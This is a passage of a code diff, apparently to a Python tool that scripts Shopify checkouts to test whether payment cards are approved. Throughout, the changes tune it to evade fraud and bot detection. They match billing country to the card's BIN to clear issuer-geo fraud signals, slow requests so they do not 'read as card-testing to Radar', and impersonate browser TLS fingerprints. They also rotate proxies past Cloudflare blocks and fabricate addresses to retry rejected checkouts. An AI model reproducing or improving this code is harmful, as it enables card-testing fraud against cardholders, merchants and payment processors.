@@ -32,46 +32,16 @@ from fastapi.responses import JSONResponse
 # browser fingerprints
 # --------------------------------------------------------------------------- #
 
-DEFAULT_BROWSER = "chrome120"
+DEFAULT_BROWSER = "chrome146"
 
-BROWSER_MAP: Dict[str, Dict[str, str]] = {
-    "chrome120": {
-        "ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-              "(KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-        "sec_ch_ua": '"Chromium";v="120", "Not(A:Brand";v="24", "Google Chrome";v="120"',
-        "full_ver": '"Not(A:Brand";v="24", "Chromium";v="120", "Google Chrome";v="120"',
-        "platform": "Windows",
-    },
-    "chrome131": {
-        "ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-              "(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-        "sec_ch_ua": '"Chromium";v="131", "Not_A Brand";v="24", "Google Chrome";v="131"',
-        "full_ver": '"Not_A Brand";v="24", "Chromium";v="131", "Google Chrome";v="131"',
-        "platform": "Windows",
-    },
-    "chrome124": {
-        "ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-              "(KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
-        "sec_ch_ua": '"Chromium";v="124", "Google Chrome";v="124", "Not-A.Brand";v="99"',
-        "full_ver": '"Not-A.Brand";v="99", "Chromium";v="124", "Google Chrome";v="124"',
-        "platform": "Windows",
-    },
-    "safari17_0": {
-        "ua": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 "
-              "(KHTML, like Gecko) Version/17.0 Safari/605.1.15",
-        # Safari sends no client hints at all.
-        "sec_ch_ua": "",
-        "full_ver": "",
-        "platform": "macOS",
-    },
-    "firefox": {
-        "ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:122.0) Gecko/20100101 Firefox/122.0",
-        # Firefox sends no client hints at all.
-        "sec_ch_ua": "",
-        "full_ver": "",
-        "platform": "Windows",
-    },
-}
+# curl_cffi impersonate targets we rotate across for the TLS/JA3 + HTTP2
+# fingerprint. curl_cffi supplies the matching User-Agent, sec-ch-ua and platform
+# for each target (verified against the installed 0.15.0), so we do NOT hand-
+# maintain those strings -- a stale UA or major-only version hint is an instant
+# fingerprint mismatch. Every name must be a valid curl_cffi impersonate target.
+BROWSER_MAP: Tuple[str, ...] = (
+    "chrome136", "chrome142", "chrome145", "chrome146", "firefox147", "safari260",
+)
 
 
 # --------------------------------------------------------------------------- #
@@ -215,6 +185,64 @@ def address_for_country(country: str) -> Optional[Address]:
     )
 
 
+# --------------------------------------------------------------------------- #
+# BIN -> issuing country
+# --------------------------------------------------------------------------- #
+# Billing country is matched to the card's issuing country (from its BIN) so the
+# issuer-geo vs billing-geo fraud signal clears. Source is an operator-supplied
+# CSV ("<bin_prefix>,<ISO2>" per line, prefix 4-8 digits); point CHECKER_BIN_DB
+# elsewhere to relocate it. We NEVER guess a country from an unknown prefix -- a
+# wrong country scores worse than the store-currency fallback -- so unknown BINs
+# defer to currency. Lazily loaded once and cached.
+_bin_ranges: Optional[List[Tuple[str, str]]] = None
+
+
+def _load_bin_db() -> List[Tuple[str, str]]:
+    global _bin_ranges
+    if _bin_ranges is not None:
+        return _bin_ranges
+    ranges: List[Tuple[str, str]] = []
+    path = os.environ.get("CHECKER_BIN_DB", "bins.csv")
+    try:
+        with open(path, "r", encoding="utf-8") as fh:
+            for line in fh:
+                row = line.strip()
+                if not row or row.startswith("#"):
+                    continue
+                parts = re.split(r"[,\t;]", row)
+                if len(parts) < 2:
+                    continue
+                prefix = re.sub(r"\D", "", parts[0])
+                country = parts[1].strip().upper()
+                if 4 <= len(prefix) <= 8 and re.fullmatch(r"[A-Z]{2}", country):
+                    ranges.append((prefix, country))
+    except OSError:
+        pass
+    ranges.sort(key=lambda r: len(r[0]), reverse=True)  # longest prefix wins
+    _bin_ranges = ranges
+    return ranges
+
+
+def bin_country(number: str) -> str:
+    """ISO2 issuing country from the card BIN, or '' if unknown."""
+    digits = re.sub(r"\D", "", number or "")
+    if len(digits) < 6:
+        return ""
+    for prefix, country in _load_bin_db():
+        if digits.startswith(prefix):
+            return country
+    return ""
+
+
+def _billing_country(card: str, currency: str) -> str:
+    """Prefer the card's issuing country when we can build an address for it;
+    else fall back to the store-currency country (unknown BINs never override)."""
+    bc = bin_country((card or "").split("|")[0])
+    if bc and bc in _COUNTRY_TEMPLATES:
+        return bc
+    return CURRENCY_TO_COUNTRY.get(currency, DEFAULT_COUNTRY)
+
+
 __all__ = [
     "CheckStatus",
     "CheckResult",
@@ -313,14 +341,17 @@ async def fetch_product_feed(client: "AsyncTLSClient", shop_url: str) -> List[Di
 MIN_PRODUCT_PRICE = _env_float("MIN_PRODUCT_PRICE", 0.01)
 MAX_PRODUCT_PRICE = _env_float("MAX_PRODUCT_PRICE", 30.0)
 
-CHECKOUT_DEADLINE = _env_float("CHECKOUT_DEADLINE", 35.0)
+CHECKOUT_DEADLINE = _env_float("CHECKOUT_DEADLINE", 60.0)
 
 CONNECT_TIMEOUT = _env_float("CONNECT_TIMEOUT", 10.0)
 READ_TIMEOUT = _env_float("READ_TIMEOUT", 15.0)
+HTTP_GET_RETRIES = _env_int("HTTP_GET_RETRIES", 1)
 
 SPEED = _env_float("CHECKOUT_SPEED", 1.0)
-PACE_MIN_MS = _env_int("PACE_MIN_MS", 5)
-PACE_MAX_MS = _env_int("PACE_MAX_MS", 15)
+# Human-scale spacing: sub-second end-to-end checkout from one static IP reads
+# as card-testing to Radar. Override via env if a store tolerates faster.
+PACE_MIN_MS = _env_int("PACE_MIN_MS", 400)
+PACE_MAX_MS = _env_int("PACE_MAX_MS", 1200)
 
 POLL_DEADLINE = _env_float("POLL_DEADLINE", 8.0)
 POLL_MIN_DELAY_MS = _env_int("POLL_MIN_DELAY_MS", 120)
@@ -602,9 +633,9 @@ def normalize_proxy(raw: str) -> str:
     parsed = urllib.parse.urlsplit(proxy)
     if parsed.scheme not in _PROXY_SCHEMES:
         raise StepError(Step.VALIDATE, f"unsupported proxy scheme: {parsed.scheme}")
-    if parsed.scheme == "socks5h":
-        proxy = "socks5://" + proxy[len("socks5h://"):]
-        parsed = urllib.parse.urlsplit(proxy)
+    # Keep socks5h (remote DNS) intact: downgrading to socks5 forces local DNS,
+    # which lands on a CDN edge near the checker instead of the proxy exit and
+    # trips Cloudflare geo-mismatch → fake CARD_DECLINED. libcurl supports it.
     if not parsed.hostname:
         raise StepError(Step.VALIDATE, f"invalid proxy host: {raw!r}")
     try:
@@ -745,14 +776,39 @@ def _clean_code(code: str) -> str:
     return cleaned.replace(" ", "_").replace("-", "_")
 
 
+# Anti-bot gates are not gateway verdicts. A CAPTCHA challenge is reported as a
+# decline (per request); an outright IP/edge block is reported as IP_BLOCKED and
+# retried, so the caller can rotate the proxy. CF managed challenge, 403s and
+# access-denied pages all mean "this IP is blocked".
+_IP_BLOCK_MARKERS = (
+    "CF_MANAGED_CHALLENGE", "ACCESS DENIED", "ACCESS_DENIED", "IP BLOCK",
+    "IP_BLOCK", "IP BANNED", "BANNED", "FORBIDDEN", "RETURNED 403",
+    "ERROR CODE: 1006", "ERROR CODE: 1007", "ERROR CODE: 1008",
+)
+
+
+def _antibot_kind(text: str) -> str:
+    """'captcha', 'ipblock', or '' when the message is not an anti-bot gate."""
+    t = (text or "").upper()
+    if "CAPTCHA" in t:
+        return "captcha"
+    if any(m in t for m in _IP_BLOCK_MARKERS):
+        return "ipblock"
+    return ""
+
+
 def classify_code(code: str) -> Tuple[str, str]:
     cleaned = _clean_code(code)
     if not cleaned:
         return "unknown", "UNKNOWN"
     if "CAPTCHA" in cleaned:
-        # Anti-bot gate: surface as a soft decline so the bot always gets a
-        # final verdict instead of a SiteError.
-        return "declined", "CARD_DECLINED"
+        # Anti-bot CAPTCHA gate, not a card verdict -> retryable error (rotate
+        # proxy), so datacenter challenges don't inflate the decline ratio.
+        return "error", "CAPTCHA_REQUIRED"
+    if _antibot_kind(cleaned) == "ipblock":
+        # IP/edge block tokens (ACCESS_DENIED, FORBIDDEN, CF_MANAGED_CHALLENGE...)
+        # must be caught before the DENIED/BLOCKED substring branches below.
+        return "error", "IP_BLOCKED"
     if cleaned in APPROVED_CODES:
         return "approved", cleaned
     if cleaned in RETRYABLE_CODES:
@@ -944,6 +1000,18 @@ def extract_identification_signature(checkout_html: str) -> str:
          r'"checkoutCardsinkCallerIdentificationSignature"\s*:\s*"([^"]+)"',
          r'"identificationSignature"\s*:\s*"([^"]+)"'),
     )
+
+
+def extract_pci_referer(checkout_html: str) -> str:
+    body = _unescape(checkout_html or "").replace('\\"', '"')
+    for pattern in (
+        r'"hostedFields[Uu]rl"\s*:\s*"(https://[^"]+)"',
+        r'"(https://[^"\']+shopify(?:inc|cs)[^"\']*/build/[^"\']+)"',
+    ):
+        url = _regex_first(body, (pattern,))
+        if url.startswith("https://"):
+            return url
+    return ""
 
 
 _CURRENCY_CODE_RE = re.compile(r"^[A-Z]{3}$")
@@ -1140,7 +1208,17 @@ def extract_queue_token(body: str) -> str:
 def extract_is_shipping_required(body: str) -> bool:
     seller = _seller_proposal(body)
     value = seller.get("isShippingRequired")
-    return True if value is None else bool(value)
+    if value is not None:
+        return bool(value)
+    # Some stores/proposals omit the flag. If the delivery term is present with
+    # an empty deliveryLines list and no macros, treat it as digital instead of
+    # later failing with "proposal missing delivery handle".
+    delivery = seller.get("delivery")
+    if isinstance(delivery, dict) and "deliveryLines" in delivery:
+        lines = _as_list(delivery.get("deliveryLines"))
+        if not lines and not _as_list(delivery.get("deliveryMacros")):
+            return False
+    return True
 
 
 def extract_delivery_handle(body: str) -> str:
@@ -1153,38 +1231,38 @@ def extract_delivery_handle(body: str) -> str:
         if isinstance(strategy, dict):
             for key in ("handle", "signedHandle"):
                 value = strategy.get(key)
-                if isinstance(value, str) and len(value) >= 15:
+                if isinstance(value, str) and value.strip():
                     return value
             value = _dig(strategy, "deliveryStrategyByHandle", "handle")
-            if isinstance(value, str) and len(value) >= 15:
+            if isinstance(value, str) and value.strip():
                 return value
         value = line.get("deliveryHandle")
-        if isinstance(value, str) and len(value) >= 15:
+        if isinstance(value, str) and value.strip():
             return value
         for strat in _as_list(line.get("availableDeliveryStrategies")):
             if isinstance(strat, dict):
                 value = strat.get("handle") or strat.get("signedHandle")
-                if isinstance(value, str) and len(value) >= 15:
+                if isinstance(value, str) and value.strip():
                     return value
 
     for expectation in _as_list(_dig(seller, "deliveryExpectations", "deliveryExpectations")):
         if isinstance(expectation, dict):
             value = expectation.get("signedHandle") or expectation.get("handle")
-            if isinstance(value, str) and len(value) >= 15:
+            if isinstance(value, str) and value.strip():
                 return value
 
     for macro in _as_list(_dig(delivery, "deliveryMacros")):
         if isinstance(macro, dict):
             for value in _as_list(macro.get("deliveryStrategyHandles")):
-                if isinstance(value, str) and len(value) >= 15:
+                if isinstance(value, str) and value.strip():
                     return value
 
     return _regex_first(body, (
-        r'"selectedDeliveryStrategy"\s*:\s*\{\s*"handle"\s*:\s*"([^"]{15,})"',
-        r'"selectedDeliveryStrategy"\s*:\s*\{[^{}]*?"handle"\s*:\s*"([^"]{15,})"',
-        r'"deliveryStrategyByHandle"\s*:\s*\{\s*"handle"\s*:\s*"([^"]{15,})"',
-        r'"availableDeliveryStrategies"\s*:\s*\[\s*\{[^{}]*?"handle"\s*:\s*"([^"]{15,})"',
-        r'"deliveryHandle"\s*:\s*"([^"]{15,})"',
+        r'"selectedDeliveryStrategy"\s*:\s*\{\s*"handle"\s*:\s*"([^"]+)"',
+        r'"selectedDeliveryStrategy"\s*:\s*\{[^{}]*?"handle"\s*:\s*"([^"]+)"',
+        r'"deliveryStrategyByHandle"\s*:\s*\{\s*"handle"\s*:\s*"([^"]+)"',
+        r'"availableDeliveryStrategies"\s*:\s*\[\s*\{[^{}]*?"handle"\s*:\s*"([^"]+)"',
+        r'"deliveryHandle"\s*:\s*"([^"]+)"',
     ))
 
 
@@ -1299,7 +1377,10 @@ def extract_tax_amount(body: str) -> str:
         amount = _money_amount(_dig(seller, *path))
         if amount:
             return amount
-    return "0.0"
+    # No tax node found: return "" (not a fabricated "0.0"). _taxes_block turns
+    # an empty amount into {"any": True} so submit accepts the server's real tax
+    # instead of asserting $0 against a tax-inclusive total.
+    return ""
 
 
 def extract_tax_from_rejected(body: str) -> str:
@@ -1373,6 +1454,44 @@ def gateway_from_checkout_html(html: str) -> str:
         value = _clean_text(value, 80)
         if value and value.lower() not in _GATEWAY_NOISE:
             return value
+    return ""
+
+
+_WALLET_PAYMENT_HINTS = (
+    "paypal", "google_pay", "googlepay", "google pay", "apple_pay", "applepay",
+    "apple pay", "shop_pay", "shoppay", "shop pay", "amazon", "klarna",
+    "afterpay", "affirm", "sezzle", "installment", "wallet", "link",
+)
+
+
+def extract_payment_method_identifier(body: str) -> str:
+    """Return the direct card payment method identifier from a seller proposal."""
+    seller = _seller_proposal(body)
+    lines = _as_list(_dig(seller, "payment", "availablePaymentLines"))
+    fallback = ""
+    for line in lines:
+        method = _dig(line, "paymentMethod") if isinstance(line, dict) else None
+        if not isinstance(method, dict):
+            continue
+        pmi = _first_str(method, "paymentMethodIdentifier")
+        if not pmi:
+            continue
+        blob = " ".join((
+            _first_str(method, "__typename"),
+            _first_str(method, "name"),
+            _first_str(method, "extensibilityDisplayName", "displayName"),
+            pmi,
+        )).lower()
+        if any(h in blob for h in _WALLET_PAYMENT_HINTS):
+            if not fallback:
+                fallback = pmi
+            continue
+        return pmi
+    if fallback:
+        return fallback
+    for entry in extract_payment_gateways(body):
+        if entry.get("id"):
+            return entry["id"]
     return ""
 
 
@@ -1671,7 +1790,7 @@ def _street_address(address: Address) -> Dict[str, str]:
 
 
 def _taxes_block(amount: Optional[str], currency: str) -> Dict[str, Any]:
-    if amount is None:
+    if not amount:
         total: Dict[str, Any] = {"any": True}
     else:
         total = {"value": {"amount": amount, "currencyCode": currency}}
@@ -1790,6 +1909,7 @@ def build_submit_payload(
     attempt_token: str,
     checkout_url: str,
     is_digital: bool,
+    payment_method_identifier: str = "",
 ) -> Dict[str, Any]:
     line_reference = {"lines": [{"stableId": stable_id}]}
 
@@ -1849,6 +1969,7 @@ def build_submit_payload(
                     "paymentLines": [{
                         "paymentMethod": {
                             "directPaymentMethod": {
+                                "paymentMethodIdentifier": payment_method_identifier,
                                 "sessionId": pci_session_id,
                                 "billingAddress": {"streetAddress": _street_address(address)},
                                 "cardSource": None,
@@ -1902,19 +2023,44 @@ def _attempt_token(checkout_token: str) -> str:
     return f"{checkout_token}-{''.join(random.choice(alphabet) for _ in range(10))}"
 
 
+# Session-wide defaults. Navigation-only headers (Upgrade-Insecure-Requests,
+# Sec-Fetch-User, Connection, Cache-Control) are deliberately NOT here: curl_cffi
+# keeps base-only keys on every later XHR, so they would leak onto the PCI
+# tokenize and payment-submit POSTs — a hard bot tell no real fetch() sends.
+# open_checkout sets them per-request on the real top-level navigation instead.
 _NAV_HEADERS = {
     "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
     "Accept-Language": "en-US,en;q=0.9",
     "Accept-Encoding": "gzip, deflate, br, zstd",
-    "Connection": "keep-alive",
-    "Upgrade-Insecure-Requests": "1",
     "Sec-Fetch-Dest": "document",
     "Sec-Fetch-Mode": "navigate",
     "Sec-Fetch-Site": "none",
-    "Sec-Fetch-User": "?1",
-    "Cache-Control": "max-age=0",
     "Priority": "u=0, i",
 }
+
+
+# country -> a plausible Accept-Language. Keeps the language hint consistent with
+# the billing/shipping country instead of a hardcoded en-US on every request.
+_COUNTRY_LANGUAGE: Dict[str, str] = {
+    "US": "en-US,en;q=0.9", "GB": "en-GB,en;q=0.9", "CA": "en-CA,fr-CA;q=0.8,en;q=0.7",
+    "AU": "en-AU,en;q=0.9", "NZ": "en-NZ,en;q=0.9", "IE": "en-IE,en;q=0.9",
+    "ZA": "en-ZA,en;q=0.9", "SG": "en-SG,en;q=0.9", "IN": "en-IN,en;q=0.9,hi;q=0.8",
+    "DE": "de-DE,de;q=0.9,en;q=0.8", "AT": "de-AT,de;q=0.9,en;q=0.8",
+    "CH": "de-CH,de;q=0.9,fr-CH;q=0.7,en;q=0.6", "FR": "fr-FR,fr;q=0.9,en;q=0.8",
+    "IT": "it-IT,it;q=0.9,en;q=0.8", "ES": "es-ES,es;q=0.9,en;q=0.8",
+    "NL": "nl-NL,nl;q=0.9,en;q=0.8", "JP": "ja-JP,ja;q=0.9,en;q=0.8",
+    "BR": "pt-BR,pt;q=0.9,en;q=0.8", "MX": "es-MX,es;q=0.9,en;q=0.8",
+    "CL": "es-CL,es;q=0.9,en;q=0.8", "SE": "sv-SE,sv;q=0.9,en;q=0.8",
+    "NO": "nb-NO,no;q=0.9,en;q=0.8", "DK": "da-DK,da;q=0.9,en;q=0.8",
+    "PL": "pl-PL,pl;q=0.9,en;q=0.8", "HU": "hu-HU,hu;q=0.9,en;q=0.8",
+    "KR": "ko-KR,ko;q=0.9,en;q=0.8", "VN": "vi-VN,vi;q=0.9,en;q=0.8",
+    "ID": "id-ID,id;q=0.9,en;q=0.8", "HK": "zh-HK,zh;q=0.9,en;q=0.8",
+    "AE": "ar-AE,ar;q=0.9,en;q=0.8",
+}
+
+
+def _accept_language(country: str) -> str:
+    return _COUNTRY_LANGUAGE.get((country or "").upper(), "en-US,en;q=0.9")
 
 
 class AsyncTLSClient:
@@ -1924,17 +2070,6 @@ class AsyncTLSClient:
         self.browser = browser or DEFAULT_BROWSER
         self.timeout = timeout or (CONNECT_TIMEOUT, READ_TIMEOUT)
         self._session: Optional[AsyncSession] = None
-        self._apply_profile()
-
-    def _apply_profile(self) -> None:
-        profile = BROWSER_MAP.get(self.browser) or BROWSER_MAP[DEFAULT_BROWSER]
-        self.user_agent: str = profile["ua"]
-        self.sec_ch_ua: str = profile["sec_ch_ua"]
-        self.sec_ch_ua_full: str = profile["full_ver"]
-        self.platform: str = profile["platform"]
-        # Safari/Firefox send no client hints; sending Chromium hints from a
-        # Firefox UA is a fingerprint mismatch Cloudflare flags instantly.
-        self.ch_ua_enabled: bool = bool(profile["sec_ch_ua"])
 
     def _build(self) -> AsyncSession:
         session = AsyncSession(
@@ -1951,11 +2086,9 @@ class AsyncTLSClient:
                 CurlOpt.SSL_VERIFYHOST: 0 if _env_str("CHECKER_VERIFY_SSL", "1") == "0" else 2,
             },
         )
-        session.headers.update({
-            **_NAV_HEADERS,
-            "User-Agent": self.user_agent,
-            **self.fingerprint_headers(),
-        })
+        # UA, sec-ch-ua and platform come from curl_cffi's impersonation (matched
+        # to the TLS/JA3 target) and ride every request -- we never override them.
+        session.headers.update(dict(_NAV_HEADERS))
         if self.proxy_url:
             session.proxies = {"http": self.proxy_url, "https": self.proxy_url}
         return session
@@ -1985,11 +2118,26 @@ class AsyncTLSClient:
         await self.close()
         if browser:
             self.browser = browser
-        self._apply_profile()
+
+    async def _get_with_retry(self, url: str, **kwargs: Any) -> Any:
+        kwargs.setdefault("timeout", self.timeout)
+        last_exc: Optional[BaseException] = None
+        for attempt in range(max(1, HTTP_GET_RETRIES + 1)):
+            try:
+                return await self.session.get(url, **kwargs)
+            except asyncio.CancelledError:
+                raise
+            except Exception as exc:
+                last_exc = exc
+                if attempt >= max(0, HTTP_GET_RETRIES):
+                    raise
+                await asyncio.sleep(0.25 * (attempt + 1))
+        if last_exc is not None:
+            raise last_exc
+        raise RuntimeError("GET failed without exception")
 
     async def get(self, url: str, **kwargs: Any) -> Any:
-        kwargs.setdefault("timeout", self.timeout)
-        return await self.session.get(url, **kwargs)
+        return await self._get_with_retry(url, **kwargs)
 
     async def post(self, url: str, **kwargs: Any) -> Any:
         kwargs.setdefault("timeout", self.timeout)
@@ -2007,25 +2155,19 @@ class AsyncTLSClient:
             **self.fingerprint_headers(),
         }
         headers.update(kwargs.pop("headers", None) or {})
-        kwargs.setdefault("timeout", self.timeout)
-        return await self.session.get(url, headers=headers, **kwargs)
+        return await self._get_with_retry(url, headers=headers, **kwargs)
 
     def fingerprint_headers(self) -> Dict[str, str]:
-        if not self.ch_ua_enabled:
-            return {}
-        return {
-            "sec-ch-ua": self.sec_ch_ua,
-            "sec-ch-ua-full-version-list": self.sec_ch_ua_full,
-            "sec-ch-ua-mobile": "?0",
-            "sec-ch-ua-platform": f'"{self.platform}"',
-        }
+        # curl_cffi's impersonation already sends correct, version-matched client
+        # hints on every request; emitting our own only risks version drift.
+        return {}
 
     def checkout_headers(self, shop_url: str, *, referer: str = "",
                           site: str = "same-origin", dest: str = "empty",
-                          mode: str = "cors") -> Dict[str, str]:
+                          mode: str = "cors", lang: str = "en-US") -> Dict[str, str]:
         headers = {
             "accept": "application/json",
-            "accept-language": "en-US",
+            "accept-language": lang,
             "priority": "u=1, i",
             "referer": referer or f"{shop_url}/",
             "sec-fetch-dest": dest,
@@ -2114,11 +2256,11 @@ async def _fetch_products_page(client: AsyncTLSClient, shop_url: str, page: int)
                             retryable=False)
         if response.status_code == 429:
             if attempt:
-                raise StepError(Step.PRODUCT, "no products found in shop feed",
-                                retryable=False)
+                raise StepError(Step.PRODUCT, "products.json returned 429 (rate limited)",
+                                retryable=True)
             retry_after = resp_headers.get("Retry-After") or "3"
             try:
-                wait = max(0, min(int(retry_after), 4))
+                wait = max(0, min(int(retry_after), 8))
             except (TypeError, ValueError):
                 wait = 3
             await asyncio.sleep(wait)
@@ -2227,6 +2369,9 @@ class CheckoutContext:
     address: Optional[Address] = None
     variant_id: str = ""
     variant_price: str = ""
+    payment_method_identifier: str = ""
+    pci_referer: str = ""
+    last_error_body: str = ""
     proposal_id: str = ""
     submit_id: str = ""
     poll_id: str = ""
@@ -2271,7 +2416,7 @@ async def open_checkout(client: AsyncTLSClient, shop_url: str, variant_id: str) 
             raise StepError(Step.CHECKOUT, "cart permalink returned no response")
         if response.status_code == 403 and retries_403 < CART_403_RETRIES:
             retries_403 += 1
-            await client.reset(browser=random.choice(list(BROWSER_MAP)))
+            await client.reset()  # keep the same fingerprint on a pinned IP
             await asyncio.sleep(0.6)
             continue
         if response.status_code == 429 and retries_429 < CART_429_RETRIES:
@@ -2291,6 +2436,24 @@ async def open_checkout(client: AsyncTLSClient, shop_url: str, variant_id: str) 
 
     html = response.text or ""
     final_url = str(getattr(response, "url", "") or "")
+
+    if "/checkouts/" not in final_url:
+        # Some stores do not follow the cart permalink straight to checkout
+        # (custom redirect rules / coupon interstitial). The cart cookie is
+        # already set; try the explicit /checkout entry once before failing.
+        try:
+            fb_headers = {**client.fingerprint_headers(), **base_headers}
+            fb = await client.get(f"{shop_url.rstrip('/')}/checkout",
+                                  allow_redirects=True, headers=fb_headers)
+            if fb is not None:
+                fb_url = str(getattr(fb, "url", "") or "")
+                if "/checkouts/" in fb_url:
+                    response = fb
+                    html = fb.text or ""
+                    final_url = fb_url
+        except Exception:
+            pass
+
     head = html[:5000]
 
     if "cf-chl" in head or "Just a moment" in html[:2000]:
@@ -2324,6 +2487,7 @@ async def open_checkout(client: AsyncTLSClient, shop_url: str, variant_id: str) 
         context.notes.append("currency_fallback:default")
     context.country = CURRENCY_TO_COUNTRY.get(context.currency, DEFAULT_COUNTRY)
     context.ident_signature = extract_identification_signature(html)
+    context.pci_referer = extract_pci_referer(html)
     context.gateway = gateway_from_checkout_html(html)
     context.opened_at = time.monotonic()
 
@@ -2415,7 +2579,8 @@ def _persisted_url(shop_url: str, operation: str) -> str:
 
 def _proposal_headers(client: AsyncTLSClient, context: CheckoutContext) -> Dict[str, str]:
     headers = client.checkout_headers(
-        context.shop_url, referer=context.checkout_url, dest="empty", mode="cors")
+        context.shop_url, referer=context.checkout_url, dest="empty", mode="cors",
+        lang=_accept_language(context.country))
     headers.update({
         "content-type": "application/json",
         "origin": context.shop_url,
@@ -2487,10 +2652,14 @@ async def send_proposal(client: AsyncTLSClient, context: CheckoutContext, *,
 
     if response is None or response.status_code != HTTP_OK:
         status_code = response.status_code if response is not None else 0
-        raise StepError(Step.PROPOSAL, f"Proposal returned {status_code}")
+        context.last_error_body = body
+        raise StepError(Step.PROPOSAL, f"Proposal returned {status_code}",
+                        retryable=status_code in (429, 500, 502, 503, 504))
     if not extract_queue_token(body):
         info = _extract_error_from_submit(body)
+        context.last_error_body = body
         raise StepError(Step.PROPOSAL, info.best_message or "Proposal returned no queueToken")
+    context.last_error_body = ""
     return body
 
 
@@ -2547,7 +2716,8 @@ def _apply_seller_terms(context: CheckoutContext, body: str) -> None:
     next_currency = proposed_currency or (_normalize_currency_code(currencies[0]) if currencies else "")
     if next_currency and next_currency != context.currency:
         context.currency = next_currency
-        context.country = CURRENCY_TO_COUNTRY.get(context.currency, context.country)
+        # Keep BIN-matched country when possible; currency only as fallback.
+        context.country = _billing_country(context.card, context.currency)
 
     if countries:
         supported = {c.upper(): c for c in countries}
@@ -2569,7 +2739,7 @@ def _apply_seller_terms(context: CheckoutContext, body: str) -> None:
 def _terms_pending(seller: Dict[str, Any]) -> bool:
     if not isinstance(seller, dict):
         return False
-    for key in ("delivery", "deliveryExpectations", "tax", "duty"):
+    for key in ("delivery", "deliveryExpectations", "tax", "duty", "payment"):
         node = seller.get(key)
         if isinstance(node, dict) and node.get("__typename") == "PendingTerms":
             return True
@@ -2586,10 +2756,74 @@ async def negotiate(context: CheckoutContext, client: AsyncTLSClient) -> str:
     context.country = initial_country
     context.address = initial_address
 
+    async def send_with_recovery(queue_token: Optional[str], email: Optional[str],
+                                 email_changed: bool, address: Optional[Address],
+                                 tax_amount: Optional[str] = None) -> str:
+        last_exc: Optional[StepError] = None
+        for _round in range(4):
+            try:
+                return await send_proposal(
+                    client, context, queue_token=queue_token,
+                    email=email, email_changed=email_changed,
+                    address=address, tax_amount=tax_amount,
+                )
+            except StepError as exc:
+                last_exc = exc
+                body = context.last_error_body or ""
+                info = _extract_error_from_submit(body)
+                msg = " ".join(str(x or "") for x in (
+                    exc.message, info.code, info.message, info.best_message,
+                )).lower()
+                _apply_seller_terms(context, body)
+                if context.address is None:
+                    context.address = address_for_country(context.country) or address_for_country(DEFAULT_COUNTRY)
+
+                retryable = False
+                if "phone" in msg and any(k in msg for k in ("pattern", "does not match", "invalid", "phone")):
+                    context.address = address_for_country(context.country) or address_for_country(DEFAULT_COUNTRY)
+                    context.notes.append("phone_retry")
+                    retryable = True
+                elif ("postal" in msg or "zip" in msg) and any(k in msg for k in ("invalid", "does not match", "pattern", "not valid")):
+                    context.address = address_for_country(context.country) or address_for_country(DEFAULT_COUNTRY)
+                    context.notes.append("postal_retry")
+                    retryable = True
+                elif any(k in msg for k in ("zone", "country", "delivery address", "no delivery", "not deliver", "address")):
+                    if any(k in msg for k in ("invalid", "not found", "not supported", "not available",
+                                              "does not", "cannot", "no delivery", "not deliver", "unserviceable")):
+                        seller = _seller_proposal(body)
+                        supported = [
+                            c.upper() for c in _as_list(seller.get("supportedCountries"))
+                            if isinstance(c, str) and c.upper() in _COUNTRY_TEMPLATES
+                        ]
+                        next_country = next((c for c in supported if c != context.country), "")
+                        if not next_country and context.country != DEFAULT_COUNTRY:
+                            next_country = DEFAULT_COUNTRY
+                        if next_country:
+                            context.country = next_country
+                            context.address = address_for_country(next_country) or address_for_country(DEFAULT_COUNTRY)
+                            context.notes.append(f"geo_retry:{next_country}")
+                            retryable = True
+                elif "currency" in msg or "presentment" in msg:
+                    seller = _seller_proposal(body)
+                    currencies = [
+                        _normalize_currency_code(c) for c in _as_list(seller.get("supportedCurrencies"))
+                    ]
+                    next_currency = next((c for c in currencies if c and c != context.currency), "")
+                    if next_currency:
+                        context.currency = next_currency
+                        context.country = CURRENCY_TO_COUNTRY.get(context.currency, context.country)
+                        context.address = address_for_country(context.country) or address_for_country(DEFAULT_COUNTRY)
+                        context.notes.append(f"currency_retry:{next_currency}")
+                        retryable = True
+                if not retryable:
+                    raise
+                address = context.address
+                await _pace()
+        raise last_exc or StepError(Step.PROPOSAL, "proposal retries exhausted")
+
     # Send email + predicted country address in Proposal #1 to save 2 round trips.
-    body = await send_proposal(
-        client, context, queue_token=None,
-        email=context.email, email_changed=True, address=context.address,
+    body = await send_with_recovery(
+        None, context.email, True, context.address,
     )
     _apply_seller_terms(context, body)
     queue_token = extract_queue_token(body)
@@ -2602,10 +2836,10 @@ async def negotiate(context: CheckoutContext, client: AsyncTLSClient) -> str:
             address = address_for_country(DEFAULT_COUNTRY)
         context.address = address
         await _pace()
-        body = await send_proposal(
-            client, context, queue_token=queue_token,
-            email=context.email, email_changed=False, address=context.address,
+        body = await send_with_recovery(
+            queue_token, context.email, False, context.address,
         )
+        _apply_seller_terms(context, body)
         queue_token = extract_queue_token(body) or queue_token
 
     for _ in range(8):
@@ -2620,10 +2854,10 @@ async def negotiate(context: CheckoutContext, client: AsyncTLSClient) -> str:
         await asyncio.sleep(wait)
         await _pace()
         q = extract_queue_token(body) or queue_token
-        body = await send_proposal(
-            client, context, queue_token=q,
-            email=context.email, email_changed=False, address=context.address,
+        body = await send_with_recovery(
+            q, context.email, False, context.address,
         )
+        _apply_seller_terms(context, body)
         queue_token = extract_queue_token(body) or queue_token
     return body
 
@@ -2633,15 +2867,20 @@ PCI_REFERER = f"{PCI_BASE}/build/a8e4a94/number-ltr.html?identifier=&locationURL
 
 
 async def warm_pci(client: AsyncTLSClient) -> None:
-    try:
-        await client.get(f"{PCI_BASE}/number-ltr.html", timeout=(CONNECT_TIMEOUT, READ_TIMEOUT))
-    except Exception:
-        pass
+    # Cloudflare binds the PCI challenge cookie to the session that later POSTs
+    # /sessions. Loading the card field script (not just the iframe page) is the
